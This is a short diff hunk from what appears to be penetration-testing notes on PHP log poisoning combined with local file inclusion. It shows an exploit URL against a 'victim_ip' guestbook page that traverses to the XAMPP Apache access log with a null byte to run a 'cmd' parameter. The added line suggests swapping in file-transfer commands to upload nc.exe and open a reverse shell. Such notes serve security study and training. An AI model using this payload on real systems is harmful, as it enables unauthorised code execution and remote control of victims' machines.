@@ -19,4 +19,5 @@ Make log file to contain PHP code
 ## To execute code in contaminated log contamination and use LFI to read the result
 * `http://victim_ip/addguestbook.php?name=abc&comment=b&cmd=ipconfig&LANG=../../../../../
 ../../xampp/apache/logs/access.log%00`
+* **Can replace cmd with those in "File transfer" to upload nc.exe and create reverse shell.**
 
